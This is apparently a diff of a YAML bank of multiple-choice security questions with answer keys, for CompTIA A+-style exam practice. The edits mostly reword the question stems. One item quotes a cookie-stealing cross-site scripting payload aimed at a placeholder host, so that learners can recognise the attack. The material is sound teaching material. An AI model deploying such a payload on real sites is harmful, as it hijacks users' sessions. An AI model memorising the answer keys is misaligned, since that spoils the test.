@@ -185,7 +185,7 @@ units:
 
       - id: ap2-2x-q01
         type: mcq
-        q: "On an open-plan floor, laptops docked at hot desks keep disappearing during busy afternoons. Staff and visitors on the floor all passed the badge readers downstairs. Which control addresses this theft directly?"
+        q: "On an open-plan floor, laptops docked at hot desks keep disappearing during busy afternoons. Staff members and visitors on the floor all passed the badge readers downstairs. Which of the following controls addresses this theft directly?"
         choices:
           - "Motion sensors on the ceiling"
           - "A second badge reader at the floor entrance"
@@ -195,7 +195,7 @@ units:
         why: "The thieves are people already allowed on the floor, so only something that holds the laptop in place helps. Another badge reader would admit the same people, and motion sensors are meant for detecting presence when nobody should be there."
       - id: ap2-2x-q02
         type: mcq
-        q: "A visitor centre must stop people carrying knives or other metal weapons into an auditorium, including visitors who hold a valid appointment badge. Which control is designed for this?"
+        q: "A visitor center must stop people carrying knives or other metal weapons into an auditorium, including visitors who hold a valid appointment badge. Which of the following controls is designed for this?"
         choices:
           - "An access control vestibule"
           - "A badge reader"
@@ -205,7 +205,7 @@ units:
         why: "A magnetometer detects metal carried on the body. A vestibule and a badge reader decide who enters, not what they carry, so a badge holder with a knife would pass both."
       - id: ap2-2x-q03
         type: mcq
-        q: "A company wants staff to open doors by tapping their phones on the existing NFC readers, so that lost plastic cards no longer have to be reissued. What kind of credential is this?"
+        q: "A company wants staff members to open doors by tapping their phones on the existing NFC readers, so that lost plastic cards no longer have to be reissued. Which of the following kinds of credential is this?"
         choices:
           - "A mobile digital key"
           - "A key fob"
@@ -215,7 +215,7 @@ units:
         why: "A credential held on the phone and presented over NFC or Bluetooth is a mobile digital key. Key fobs and smart cards are the separate physical items the company is trying to move away from."
       - id: ap2-2x-m01
         type: multi
-        q: "Which TWO physical controls DETECT an intruder, rather than only deterring or delaying one? Choose TWO."
+        q: "Which of the following physical controls DETECT an intruder, rather than only deterring or delaying one? (Choose two.)"
         choices:
           - "Motion sensors"
           - "A perimeter fence"
@@ -226,7 +226,7 @@ units:
         why: "Motion sensors and door-contact alarms register that someone is present or a door has opened. Fences and bollards delay or block, and lighting deters and helps cameras, but none of them notices anyone by itself."
       - id: ap2-2x-q04
         type: mcq
-        q: "An attacker persuaded a mobile carrier to move a manager's number to a new SIM, then used the text-message sign-in codes to take over his mailbox. Which second factor should replace text codes so that this attack no longer works?"
+        q: "An attacker persuaded a mobile carrier to move a manager's number to a new SIM, then used the text-message sign-in codes to take over the manager's mailbox. Which of the following second factors should replace text codes so that this attack no longer works?"
         choices:
           - "Codes read out by an automated voice call"
           - "A hardware security key"
@@ -236,13 +236,13 @@ units:
         why: "A hardware key must be physically present and is not tied to a phone number. Voice-call codes go to the same hijacked number, and emailing codes to the mailbox being protected is circular."
       - id: ap2-2x-q05
         type: mcq
-        q: "A school adopts a cloud learning platform. Staff should sign in through the school's identity provider with their existing credentials, and the platform should trust a signed statement from that provider instead of storing any passwords. Which standard is used?"
+        q: "A school adopts a cloud learning platform. Staff members should sign in through the school's identity provider with their existing credentials, and the platform should trust a signed statement from that provider instead of storing any passwords. Which of the following standards is used?"
         choices: ["Kerberos", "RADIUS", "SAML", "TACACS+"]
         answer: 2
         why: "SAML passes a signed assertion from an identity provider to a web service, which is exactly web single sign-on to a third party. Kerberos authenticates inside a Windows domain; it is not how a separate cloud web application trusts a school's sign-in."
       - id: ap2-2x-q06
         type: mcq
-        q: "An audit finds fourteen accounts permanently in Domain Admins, although administrative work is needed only a few hours a month. Admins must still be able to elevate quickly when a task is approved. Which approach fixes this?"
+        q: "An audit finds fourteen accounts permanently in Domain Admins, although administrative work is needed only a few hours a month. Administrators must still be able to elevate quickly when a task is approved. Which of the following approaches fixes this?"
         choices:
           - "Move the accounts into the Power Users group"
           - "Turn off User Account Control for the admins"
@@ -252,7 +252,7 @@ units:
         why: "JIT access through PAM removes standing privilege and grants it only for an approved window. Rotating passwords leaves the fourteen accounts with permanent rights, and Power Users grants nothing useful on current Windows."
       - id: ap2-2x-q07
         type: mcq
-        q: "A user switched off Microsoft Defender Antivirus real-time protection in Windows Security to speed up a large copy. Later it is on again, and nobody touched it. What is the explanation?"
+        q: "A user switched off Microsoft Defender Antivirus real-time protection in Windows Security to speed up a large copy. Later it is on again, and nobody touched it. Which of the following is the explanation?"
         choices:
           - "The switch-off is temporary by design"
           - "Malware switched it back on to hide its presence"
@@ -262,7 +262,7 @@ units:
         why: "Windows Security only lets a user switch real-time protection off for a short time; it re-enables itself automatically. Malware wants protection off, not on, so that explanation runs the wrong way."
       - id: ap2-2x-q08
         type: mcq
-        q: "A licensed design program receives files from colleagues on a port it picks at random each time it starts. It must work through Windows Defender Firewall without opening a wide port range. Which rule is BEST?"
+        q: "A licensed design program receives files from colleagues on a port it picks at random each time it starts. It must work through Windows Defender Firewall without opening a wide port range. Which of the following rules is BEST?"
         choices:
           - "An inbound port rule for TCP 1024-65535"
           - "Turn off the firewall for the Private network profile only"
@@ -272,7 +272,7 @@ units:
         why: "An application rule allows whatever port that one program opens and nothing else. A fixed port rule breaks at the next start, and a broad range or a disabled profile exposes every other listening service."
       - id: ap2-2x-q09
         type: mcq
-        q: "When a home PC first joined the Wi-Fi, the user answered No to letting it be discoverable. Now she cannot see her other PC's shared folder or her network printer, though web browsing works. What is the appropriate fix?"
+        q: "When a home PC first joined the Wi-Fi, the user answered No to letting it be discoverable. Now the user cannot see the shared folder on another PC or the network printer, though web browsing works. Which of the following is the appropriate fix?"
         choices:
           - "Set the network profile to Private"
           - "Disable Windows Defender Firewall"
@@ -282,7 +282,7 @@ units:
         why: "Answering No made the network Public, which turns off network discovery and file and printer sharing; Private is right for a trusted home network. Disabling the firewall would remove protection and still leave network discovery off, because discovery is a separate setting of the Public profile."
       - id: ap2-2x-q10
         type: mcq
-        q: "A user who signs in with a local account wants her wallpaper, browser favourites and OneDrive files to follow her from her home PC to a new laptop. What should the technician set up?"
+        q: "A user who signs in with a local account wants the wallpaper, browser favorites and OneDrive files to follow from a home PC to a new laptop. Which of the following should the technician set up?"
         choices:
           - "A second local account on the laptop"
           - "A Microsoft account on both devices"
@@ -292,7 +292,7 @@ units:
         why: "A Microsoft account syncs settings and OneDrive across every device it signs in to. A matching local account on each PC is a separate identity that shares nothing, and a workgroup only groups PCs on one network."
       - id: ap2-2x-q11
         type: mcq
-        q: "A standard user must run a vendor's diagnostic tool once, and the tool needs administrative rights. Policy forbids giving staff admin accounts. What should the technician do?"
+        q: "A standard user must run a vendor's diagnostic tool once, and the tool needs administrative rights. Policy forbids giving staff members administrator accounts. Which of the following should the technician do?"
         choices:
           - "Add the user to the local Administrators group until tomorrow"
           - "Turn off User Account Control"
@@ -302,7 +302,7 @@ units:
         why: "Run as administrator raises a UAC prompt where the technician types admin credentials, elevating that one program without changing the user's account. A temporary Administrators membership breaks the policy and is easily forgotten."
       - id: ap2-2x-q12
         type: mcq
-        q: "On a shared family PC, a user set the Hidden attribute on a folder of tax returns and believes the others can no longer open it. What should the technician tell her?"
+        q: "On a shared family PC, a user set the Hidden attribute on a folder of tax returns and believes the others can no longer open it. Which of the following should the technician tell the user?"
         choices:
           - "Hidden folders are encrypted automatically with EFS for her account"
           - "Hidden folders can be opened only by administrators"
@@ -312,7 +312,7 @@ units:
         why: "Attributes change how Explorer shows a folder, and anyone can tick 'Show hidden items'; access is controlled by NTFS permissions. Encryption is a separate, deliberate step."
       - id: ap2-2x-q13
         type: mcq
-        q: "Joining a PC to corp.example.local fails with 'An Active Directory domain controller for the domain could not be contacted'. The PC can ping the domain controller by IP address, and ipconfig shows its DNS server is 8.8.8.8. What is the fix?"
+        q: "Joining a PC to corp.example.local fails with 'An Active Directory domain controller for the domain could not be contacted'. The PC can ping the domain controller by IP address, and ipconfig shows its DNS server is 8.8.8.8. Which of the following is the fix?"
         choices:
           - "Set the PC's DNS server to the domain's DNS server"
           - "Change the PC's subnet mask to match the domain controller's"
@@ -322,7 +322,7 @@ units:
         why: "Clients find domain controllers through DNS records that only the domain's DNS servers hold; a public resolver knows nothing of corp.example.local. The successful ping proves the addressing and mask are fine."
       - id: ap2-2x-q14
         type: mcq
-        q: "A technician moves a laptop's computer object from the Workstations OU to the Kiosks OU, which has a GPO that locks the desktop down. Five minutes later the laptop is still unrestricted. What should be done next?"
+        q: "A technician moves a laptop's computer object from the Workstations OU to the Kiosks OU, which has a GPO that locks the desktop down. Five minutes later the laptop is still unrestricted. Which of the following should the technician do NEXT?"
         choices:
           - "Remove the laptop from the domain and join it again"
           - "Run gpupdate /force on the laptop, or restart it"
@@ -332,17 +332,17 @@ units:
         why: "Moving the object changes which GPOs apply, but the laptop picks them up only at the next background refresh or restart; gpupdate /force fetches them now. Rejoining the domain is unnecessary, and copying the GPO would lock down every workstation."
       - id: ap2-2x-q15
         type: mcq
-        q: "Staff save to Documents and the Desktop out of habit and lose work whenever a PC is replaced. The manager wants those folders stored on the file server without users changing where they save. Which feature fits?"
+        q: "Staff members save to Documents and the Desktop out of habit and lose work whenever a PC is replaced. The manager wants those folders stored on the file server without users changing where they save. Which of the following features fits?"
         choices:
           - "A home folder on the file server"
           - "A logon script"
-          - "BitLocker To Go"
+          - "BitLocker-To-Go"
           - "Folder redirection"
         answer: 3
         why: "Folder redirection moves Documents and Desktop to a server share while they look unchanged to the user. A home folder gives a mapped drive, but users would have to remember to save to it."
       - id: ap2-2x-q16
         type: mcq
-        q: "After a breakup, a user finds her former partner knows where she has been and quotes her private texts. He had her unlocked phone for an evening last month. Which malware is MOST likely?"
+        q: "After a breakup, a user finds that a former partner knows where the user has been and quotes the user's private texts. The former partner had the user's unlocked phone for an evening last month. Which of the following types of malware is MOST likely?"
         choices:
           - "Ransomware"
           - "Stalkerware"
@@ -352,7 +352,7 @@ units:
         why: "Location and message data reaching someone who once had physical access to the phone is the pattern of stalkerware. A cryptominer steals processing power, not personal data."
       - id: ap2-2x-o01
         type: order
-        q: "A technician has confirmed malware on a Windows 11 Home PC. Put the next steps in order."
+        q: "A technician has confirmed malware on a Windows 11 Home PC. Put the following next steps in order."
         steps:
           - "Disconnect the PC from the network"
           - "Disable System Restore"
@@ -365,7 +365,7 @@ units:
       # ── 220-1202 coverage added in the second check ──
       - id: ap2-2x-q17
         type: mcq
-        q: "A stone-masonry firm wants biometric entry to its noisy workshop. Fingerprint readers fail often because the masons' fingertips are worn, and staff wear dust masks and safety glasses, which defeat face scanning. Which biometric is MOST suitable?"
+        q: "A stone-masonry company wants biometric entry to its noisy workshop. Fingerprint readers fail often because the masons' fingertips are worn, and staff members wear dust masks and safety glasses, which defeat face scanning. Which of the following biometrics is MOST suitable?"
         choices:
           - "A retina scanner at the door"
           - "A palm vein scanner at the door"
@@ -375,7 +375,7 @@ units:
         why: "A palm scanner reads the whole hand, or the veins beneath the skin, so worn fingertips matter little and it works with masks and glasses on. Retina scanning needs the eye close to the reader without glasses, face recognition is blocked by masks, and voice recognition struggles in a noisy workshop through a mask."
       - id: ap2-2x-q18
         type: mcq
-        q: "A user's authenticator app shows six-digit codes that change every 30 seconds, but every code is rejected at sign-in. The phone's date and time were set by hand and are four minutes fast. What is the cause?"
+        q: "A user's authenticator app shows six-digit codes that change every 30 seconds, but every code is rejected at sign-in. The phone's date and time were set by hand and are four minutes fast. Which of the following is the cause?"
         choices:
           - "The app needs mobile signal to send each code"
           - "Each code is valid only once per day"
@@ -385,7 +385,7 @@ units:
         why: "TOTP codes are calculated from a shared secret and the current time, so a clock several minutes off produces codes the server will not accept; setting the time automatically fixes it. Authenticator apps work offline, and SMS plays no part in app-generated codes."
       - id: ap2-2x-q19
         type: mcq
-        q: "A new web-based help-desk tool can keep its own list of users, or look staff up over LDAP in the company's existing central database of accounts and groups. The company wants one place to manage every account. Which should it use?"
+        q: "A new web-based help desk tool can keep its own list of users, or look staff up over LDAP in the company's existing central database of accounts and groups. The company wants one place to manage every account. Which of the following should the company use?"
         choices:
           - "The tool's own user list"
           - "A shared spreadsheet of staff"
@@ -395,7 +395,7 @@ units:
         why: "A directory service, such as Active Directory, is the central database of users and groups that other systems query, so accounts are created, changed and disabled in one place. A separate user list in the tool is a second set of accounts to keep in step."
       - id: ap2-2x-q20
         type: mcq
-        q: "A user installs a free 'video converter' from a pop-up advert. It converts files as promised, but since then the firewall log shows the PC connecting to an unknown server and taking remote commands. The program has not copied itself anywhere. What is it?"
+        q: "A user installs a free 'video converter' from a pop-up ad. It converts files as promised, but since then the firewall log shows the PC connecting to an unknown server and taking remote commands. The program has not copied itself anywhere. Which of the following is it?"
         choices:
           - "A Trojan"
           - "A worm"
@@ -405,7 +405,7 @@ units:
         why: "A Trojan hides a malicious payload, here a remote-access backdoor, inside software the user installs willingly, and it does not replicate on its own. A worm spreads by itself across the network, and adware shows advertisements rather than taking remote commands."
       - id: ap2-2x-q21
         type: mcq
-        q: "Network monitoring shows a PC sending traffic to a known malicious address, yet Task Manager, the services list and a scan inside Windows show nothing unusual. An offline scan from boot media finds a modified system driver. Which kind of malware is this?"
+        q: "Network monitoring shows a PC sending traffic to a known malicious address, yet Task Manager, the services list and a scan inside Windows show nothing unusual. An offline scan from boot media finds a modified system driver. Which of the following kinds of malware is this?"
         choices:
           - "A cryptominer"
           - "A rootkit"
@@ -415,7 +415,7 @@ units:
         why: "A rootkit runs with system-level privileges, often as a driver, and hides its files, processes and connections from tools running inside the OS; scanning from outside, while it is not loaded, reveals it. A cryptominer would show heavy CPU use, and a PUP makes no attempt to hide."
       - id: ap2-2x-q22
         type: mcq
-        q: "Several staff who use one shared reception PC have had their webmail accounts taken over. Inspecting the PC, a technician finds a small adapter fitted between the keyboard's plug and the USB port. What is it MOST likely to be?"
+        q: "Several staff members who use one shared reception PC have had their webmail accounts taken over. Inspecting the PC, a technician finds a small adapter fitted between the keyboard's plug and the USB port. Which of the following is it MOST likely to be?"
         choices:
           - "A USB network adapter"
           - "A smart card reader"
@@ -582,13 +582,13 @@ units:
 
       - id: ap2-2y-q01
         type: mcq
-        q: "Stickers appear on a council car park's pay machines: 'Pay faster — scan here'. Drivers who scan are taken to a convincing payment page that takes their card details. Which attack is this?"
+        q: "Stickers appear on a city parking lot's pay machines: 'Pay faster — scan here'. Drivers who scan are taken to a convincing payment page that takes their card details. Which of the following attacks is this?"
         choices: ["Smishing", "Vishing", "QR code phishing", "Business email compromise"]
         answer: 2
         why: "The lure is a printed QR code scanned with a phone, which is QR code phishing. Smishing would arrive as a text message; here no message was sent at all."
       - id: ap2-2y-q02
         type: mcq
-        q: "An authentication log shows one account receiving these attempts in sequence: password1, Summer2025!, letmein, qwerty123, Welcome1. What kind of attack is this?"
+        q: "An authentication log shows one account receiving these attempts in sequence: password1, Summer2025!, letmein, qwerty123, Welcome1. Which of the following kinds of attack is this?"
         choices:
           - "Brute-force attack"
           - "Dictionary attack"
@@ -598,7 +598,7 @@ units:
         why: "The guesses are common passwords taken from a list, which is a dictionary attack. A brute-force attack works through every combination, so its guesses look systematic, such as aaaa, aaab, aaac."
       - id: ap2-2y-q03
         type: mcq
-        q: "A small shop's web server is flooded. The technician blocks the source address in the firewall, but the flood continues from thousands of different addresses around the world. What is happening?"
+        q: "A small store's web server is flooded. A technician blocks the source address in the firewall, but the flood continues from thousands of different addresses around the world. Which of the following is happening?"
         choices:
           - "A denial-of-service attack from one host"
           - "An evil twin attack"
@@ -608,7 +608,7 @@ units:
         why: "Traffic from thousands of addresses at once is a distributed attack, usually from a botnet, which is why blocking one address failed. A single-source DoS would have stopped once that address was blocked."
       - id: ap2-2y-q04
         type: mcq
-        q: "On a user's PC, arp -a shows the default gateway's IP address mapped to the same MAC address as a colleague's workstation. Web sessions have been slow and odd certificate warnings appear. Which attack is MOST likely?"
+        q: "On a user's PC, arp -a shows the default gateway's IP address mapped to the same MAC address as a colleague's workstation. Web sessions have been slow, and odd certificate warnings appear. Which of the following attacks is MOST likely?"
         choices:
           - "An on-path attack"
           - "An evil twin attack"
@@ -618,7 +618,7 @@ units:
         why: "ARP poisoning has made the user's PC send gateway traffic to the colleague's machine, which sits on the path and relays it. An evil twin is a fake wireless access point, and this PC is being misdirected on the existing LAN."
       - id: ap2-2y-q05
         type: mcq
-        q: "A forum's moderators find a post containing <script>fetch('https://bad.example/c?'+document.cookie)</script>. Members who viewed the thread report their sessions were hijacked. Which attack was used?"
+        q: "A forum's moderators find a post containing <script>fetch('https://bad.example/c?'+document.cookie)</script>. Members who viewed the thread report their sessions were hijacked. Which of the following attacks was used?"
         choices:
           - "SQL injection"
           - "Cross-site scripting"
@@ -628,7 +628,7 @@ units:
         why: "Script stored in a page ran in other visitors' browsers and sent their session cookies away, which is cross-site scripting. SQL injection targets the site's database, not the visitors' browsers."
       - id: ap2-2y-q06
         type: mcq
-        q: "In the week before leaving for a competitor, a salesperson copies the entire customer database to a personal USB drive, using his own valid account. What kind of threat is this?"
+        q: "In the week before leaving for a competitor, a salesperson copies the entire customer database to a personal USB drive, using his own valid account. Which of the following kinds of threat is this?"
         choices:
           - "A supply chain attack"
           - "An on-path attack"
@@ -638,7 +638,7 @@ units:
         why: "A legitimate user misusing his own access is an insider threat. Impersonation means pretending to be someone else, and he used his own identity."
       - id: ap2-2y-q07
         type: mcq
-        q: "Several firms find a backdoor on their servers. All of them had installed a correctly signed update from the same management-software vendor, whose build system had been breached. What kind of attack is this?"
+        q: "Several companies find a backdoor on their servers. All of them had installed a correctly signed update from the same management-software vendor, whose build system had been breached. Which of the following kinds of attack is this?"
         choices:
           - "A zero-day attack on each firm's servers"
           - "Spoofing of the vendor's update server"
@@ -648,7 +648,7 @@ units:
         why: "The malware arrived through a trusted vendor's genuine, signed update after its build pipeline was compromised, which is a supply chain attack. Spoofing would need a fake server, and here the update came from the real one with a valid signature."
       - id: ap2-2y-q08
         type: mcq
-        q: "A man in a hi-vis vest with a toolbox tells reception he is from the copier company and must check the server room's 'network module' urgently. He has no work order. Which technique is he using?"
+        q: "A man in a high-visibility vest with a toolbox tells reception he is from the copier company and must check the server room's 'network module' urgently. He has no work order. Which of the following techniques is he using?"
         choices:
           - "Impersonation"
           - "Shoulder surfing"
@@ -658,7 +658,7 @@ units:
         why: "He is posing as a trusted contractor to talk his way in, which is impersonation. He is not yet following anyone through a door, and shoulder surfing would mean watching someone enter information."
       - id: ap2-2y-q09
         type: mcq
-        q: "To make a game run faster, a user uninstalled the antivirus and turned off Windows Defender Firewall on a fully patched, supported PC. Which listed vulnerability does this PC now represent?"
+        q: "To make a game run faster, a user uninstalled the antivirus and turned off Windows Defender Firewall on a fully patched, supported PC. Which of the following vulnerabilities does this PC now represent?"
         choices:
           - "An end-of-life system"
           - "An unprotected system"
@@ -668,7 +668,7 @@ units:
         why: "Missing antivirus and firewall is exactly what the objectives call an unprotected system. The PC is still supported and patched, so it is neither end-of-life nor unpatched."
       - id: ap2-2y-q10
         type: mcq
-        q: "Which password policy gives the MOST resistance to a brute-force attack?"
+        q: "Which of the following password policies gives the MOST resistance to a brute-force attack?"
         choices:
           - "8 characters using upper case, lower case, digits and symbols"
           - "10 characters using lower case and digits"
@@ -678,7 +678,7 @@ units:
         why: "Sixteen characters from 36 symbols allow about 8 x 10^24 combinations, far more than eight characters from roughly 94 symbols (about 6 x 10^15); length grows the search space fastest. Frequent changes do nothing to slow a guessing attack in progress."
       - id: ap2-2y-q11
         type: mcq
-        q: "Someone booted a reception PC from a USB stick and reset the local administrator password. The drive is not encrypted. Which setting would have stopped this method?"
+        q: "Someone booted a reception PC from a USB stick and reset the local administrator password. The drive is not encrypted. Which of the following settings would have stopped this method?"
         choices:
           - "A longer screen-lock timeout"
           - "A domain password expiration policy of 30 days"
@@ -688,7 +688,7 @@ units:
         why: "Locking the firmware setup and removing USB from the boot order stops the PC starting another operating system. Windows password policies never run when Windows is not the system being started."
       - id: ap2-2y-q12
         type: mcq
-        q: "A small office's router administration page can be reached from the internet on its public address. Nobody manages it from outside the office. What should be changed?"
+        q: "A small office's router administration page can be reached from the internet on its public address. Nobody manages it from outside the office. Which of the following should be changed?"
         choices:
           - "Disable remote (WAN-side) management"
           - "Disable SSID broadcast"
@@ -698,7 +698,7 @@ units:
         why: "Management that is needed only inside the office should be reachable only from the LAN. Hiding the SSID affects the wireless network name, not who can reach the admin page from the internet."
       - id: ap2-2y-q13
         type: mcq
-        q: "A user installed a 'free coupon finder' browser extension from a link on a deals website, not from the browser's store. Since then shopping pages show extra adverts and links go to unfamiliar sites. What should the technician do FIRST?"
+        q: "A user installed a 'free coupon finder' browser extension from a link on a deals website, not from the browser's store. Since then shopping pages show extra ads, and links go to unfamiliar sites. Which of the following should the technician do FIRST?"
         choices:
           - "Clear the browser cache, cookies and browsing history"
           - "Remove the extension and review the others installed"
@@ -710,7 +710,7 @@ units:
       # ── 220-1202 coverage added in the second check ──
       - id: ap2-2y-q14
         type: mcq
-        q: "Only the four people in a company's payroll team receive an email that names each of them, mentions their new payroll software by name, and asks them to 'validate' their logins on a linked page. Which attack is this?"
+        q: "Only the four people in a company's payroll team receive an email that names each of them, mentions their new payroll software by name, and asks them to 'validate' their logins on a linked page. Which of the following attacks is this?"
         choices:
           - "Whaling"
           - "Vishing"
@@ -720,7 +720,7 @@ units:
         why: "A phishing message tailored to a small, named group using details about them is spear phishing. Whaling targets senior executives, which payroll staff are not, and vishing is carried out by phone."
       - id: ap2-2y-q15
         type: mcq
-        q: "A vulnerability scan finds a supported Windows 11 PC with antivirus and firewall running but no updates installed for seven months, because a 'tuning' tool disabled the Windows Update service. Which vulnerability does it represent?"
+        q: "A vulnerability scan finds a supported Windows 11 PC with antivirus and firewall running but no updates installed for seven months, because a 'tuning' tool disabled the Windows Update service. Which of the following vulnerabilities does it represent?"
         choices:
           - "An unpatched system"
           - "An unprotected system"
@@ -730,7 +730,7 @@ units:
         why: "The OS is supported and its protections run, but it lacks months of security fixes, which makes it an unpatched system. 'Unprotected' means missing antivirus or firewall, and end-of-life means the vendor no longer issues fixes at all."
       - id: ap2-2y-q16
         type: mcq
-        q: "During a desk check, a technician finds that a sales assistant keeps her 25 work passwords on a sticky note under the keyboard, because she 'cannot remember them all'. Which measure addresses the cause?"
+        q: "During a desk check, a technician finds that a sales assistant keeps 25 work passwords on a sticky note under the keyboard, because she 'cannot remember them all'. Which of the following measures addresses the cause?"
         choices:
           - "Make every password expire every 30 days"
           - "Provide a company password manager"
@@ -740,7 +740,7 @@ units:
         why: "A password manager remembers a unique strong password for every account behind one master credential, so nothing needs writing down. More frequent expiry and complexity rules make passwords harder to remember, and locking the note away still leaves them written down."
       - id: ap2-2y-q17
         type: mcq
-        q: "An MDM policy requires every company phone to have a screen lock. A compliance report shows one phone set to 'Swipe', and others set to a pattern, fingerprint and a six-digit PIN. Which phone fails the intent of the policy?"
+        q: "An MDM policy requires every company phone to have a screen lock. A compliance report shows one phone set to 'Swipe', and others set to a pattern, fingerprint and a six-digit PIN. Which of the following phones fails the intent of the policy?"
         choices:
           - "The phone set to a pattern"
           - "The phone using fingerprint unlock"
@@ -750,7 +750,7 @@ units:
         why: "A swipe lock only wakes the screen; anyone who picks up the phone can open it. A pattern, PIN or fingerprint each needs something the owner knows or is, though a pattern is the weakest of those."
       - id: ap2-2y-q18
         type: mcq
-        q: "A disposal checklist says hard disks moving to another department must be 'low-level formatted'. The technician runs the drive maker's zero-fill utility. What is the result?"
+        q: "A disposal checklist says hard disks moving to another department must be 'low-level formatted'. A technician runs the drive maker's zero-fill utility. Which of the following is the result?"
         choices:
           - "The platters are demagnetised and the disk is unusable"
           - "Only the file table is replaced, so data can be recovered"
@@ -787,7 +787,7 @@ units:
     items:
       - id: ap2-2z2-q01
         type: mcq
-        q: "After a company installs a third-party endpoint protection suite, a user reports that Windows Security now says Microsoft Defender Antivirus is off and asks for it to be turned back on. The suite shows as active and up to date. What should the technician do?"
+        q: "After a company installs a third-party endpoint protection suite, a user reports that Windows Security now says Microsoft Defender Antivirus is off and asks for it to be turned back on. The suite shows as active and up to date. Which of the following should the technician do?"
         choices:
           - "Turn Defender's real-time protection back on as well"
           - "Uninstall the third-party suite so Defender can run again"
@@ -797,7 +797,7 @@ units:
         why: "Defender Antivirus switches itself off when another registered antivirus product is active, so this is expected. Running two real-time scanners together causes conflicts and slowdowns, so forcing Defender back on is not the fix."
       - id: ap2-2z2-q02
         type: mcq
-        q: "A user's PC fans roar even when it is idle overnight. Task Manager shows a process named 'svchost32.exe' using 95% CPU from the user's Downloads folder, and the electricity bill has gone up. What is this MOST likely to be?"
+        q: "A user reports that a PC's fans roar even when it is idle overnight. Task Manager shows a process named 'svchost32.exe' using 95% CPU from the user's Downloads folder, and the electricity bill has gone up. Which of the following is this MOST likely to be?"
         choices:
           - "A cryptominer"
           - "A remote access trojan"
@@ -807,7 +807,7 @@ units:
         why: "Constant heavy processor use by a disguised process is the signature of a cryptominer. Spyware and keyloggers aim to stay light so they go unnoticed while they collect data."
       - id: ap2-2z2-q03
         type: mcq
-        q: "After installing a free PDF converter, a user has a new browser toolbar, a changed home page and a 'PC Optimizer' that nags for payment. The installer's 'Express' option had pre-ticked boxes she did not read. How should these extras be classed and handled?"
+        q: "After installing a free PDF converter, a user has a new browser toolbar, a changed home page and a 'PC Optimizer' that nags for payment. The installer's 'Express' option had pre-checked boxes the user did not read. Which of the following describes how these extras should be classed and handled?"
         choices:
           - "A rootkit; reimage the PC immediately"
           - "Potentially unwanted programs; uninstall them and reset the browser"
@@ -817,7 +817,7 @@ units:
         why: "Bundled extras accepted through pre-ticked boxes are PUPs: unwanted but installed with nominal consent, and removable with normal uninstall and reset tools. Nothing hides itself or encrypts files, so reimaging or ransomware handling would be out of proportion."
       - id: ap2-2z2-q04
         type: mcq
-        q: "Anti-malware on a PC reports a threat at every start-up that it cannot remove, and it reappears even after the user's applications are reinstalled. The technician suspects code that loads before Windows. What is the BEST next step?"
+        q: "Anti-malware on a PC reports a threat at every startup that it cannot remove, and it reappears even after the user's applications are reinstalled. A technician suspects code that loads before Windows. Which of the following is the BEST next step?"
         choices:
           - "Run the same scan again in Windows with the latest definitions"
           - "Disable the anti-malware software's real-time protection"
@@ -827,7 +827,7 @@ units:
         why: "Code that loads before Windows can hide from scanners running inside Windows, so the scan must run from clean media while the installed OS is not running. System Restore is disabled during malware removal, and its old points may contain the infection."
       - id: ap2-2z2-q05
         type: mcq
-        q: "A 40-person firm has EDR on every laptop, but nobody reviews its alerts at night or at weekends, and it cannot afford to hire security staff. Which addition BEST closes this gap?"
+        q: "A 40-person company has EDR on every laptop, but nobody reviews its alerts at night or on weekends, and it cannot afford to hire security staff. Which of the following additions BEST closes this gap?"
         best: true
         choices:
           - "Replace EDR with traditional signature antivirus"
@@ -843,7 +843,7 @@ units:
           - "Useful for email threats but does nothing about unwatched endpoint alerts."
       - id: ap2-2z2-q06
         type: mcq
-        q: "Several staff scanned a QR code in an email titled 'Mandatory MFA re-enrolment' and typed their passwords into a fake sign-in page on their phones. The mail filter passed the message because it saw no link. Which control would have stopped the message reaching inboxes?"
+        q: "Several staff members scanned a QR code in an email titled 'Mandatory MFA re-enrolment' and typed their passwords into a fake sign-in page on their phones. The mail filter passed the message because it saw no link. Which of the following controls would have stopped the message from reaching inboxes?"
         choices:
           - "A software firewall on each PC"
           - "Disabling AutoRun on the PCs"
@@ -853,7 +853,7 @@ units:
         why: "Only a control in the mail flow can stop a message before delivery, and one that decodes images can read the hidden link. Wi-Fi content filtering does nothing for phones browsing over mobile data, and it acts after the email has already arrived."
       - id: ap2-2z2-q07
         type: mcq
-        q: "One morning a domain user cannot sign in on a single PC; the error mentions a time and date difference between the client and the server. Other users sign in fine elsewhere. The PC's clock reads 09:14; the domain controller reads 09:27. What should be fixed?"
+        q: "One morning a domain user cannot sign in on a single PC; the error mentions a time and date difference between the client and the server. Other users sign in fine elsewhere. The PC's clock reads 09:14; the domain controller reads 09:27. Which of the following should be fixed?"
         choices:
           - "The PC's clock, by resyncing it with the domain"
           - "The user's password, which may have expired overnight"
@@ -863,7 +863,7 @@ units:
         why: "Kerberos rejects clients whose clocks differ from the domain controller by more than five minutes by default, and this one is thirteen minutes out. An expired password produces a different, explicit message."
       - id: ap2-2z2-q08
         type: mcq
-        q: "A router ACL reads, top to bottom: 1 permit tcp any host 10.0.0.5 eq 443; 2 permit ip 192.168.1.0/24 any; 3 deny ip host 192.168.1.66 any. Host 192.168.1.66 can still reach everything. Why?"
+        q: "A router ACL reads, top to bottom: 1 permit tcp any host 10.0.0.5 eq 443; 2 permit ip 192.168.1.0/24 any; 3 deny ip host 192.168.1.66 any. Host 192.168.1.66 can still reach everything. Which of the following explains this?"
         choices:
           - "Deny statements are only checked for inbound traffic"
           - "Rule 1 permits all HTTPS, so every host is allowed"
@@ -873,7 +873,7 @@ units:
         why: "ACLs are processed top-down and stop at the first match; .66 falls inside 192.168.1.0/24, so rule 2 permits it before rule 3 is reached. The deny must be placed above the broader permit."
       - id: ap2-2z2-q09
         type: mcq
-        q: "An office Wi-Fi uses one WPA2-Personal passphrase for 60 staff. When anyone leaves, the passphrase has to change on every device. Which change gives each user their own credentials that can be revoked individually?"
+        q: "An office Wi-Fi uses one WPA2-Personal passphrase for 60 staff members. When anyone leaves, the passphrase has to change on every device. Which of the following changes gives each user their own credentials that can be revoked individually?"
         choices:
           - "WPA3-Personal with a longer passphrase"
           - "WPA2-Enterprise with a RADIUS server"
@@ -883,7 +883,7 @@ units:
         why: "Enterprise mode authenticates each person against a RADIUS server, so one account can be disabled without touching anyone else. WPA3-Personal strengthens the handshake but still uses one shared passphrase."
       - id: ap2-2z2-q10
         type: mcq
-        q: "A finance officer often works on a laptop on trains and in cafés, typing payment approvals with people sitting close by. Which control BEST reduces the risk of shoulder surfing?"
+        q: "A finance officer often works on a laptop on trains and in cafés, typing payment approvals with people sitting close by. Which of the following controls BEST reduces the risk of shoulder surfing?"
         best: true
         choices:
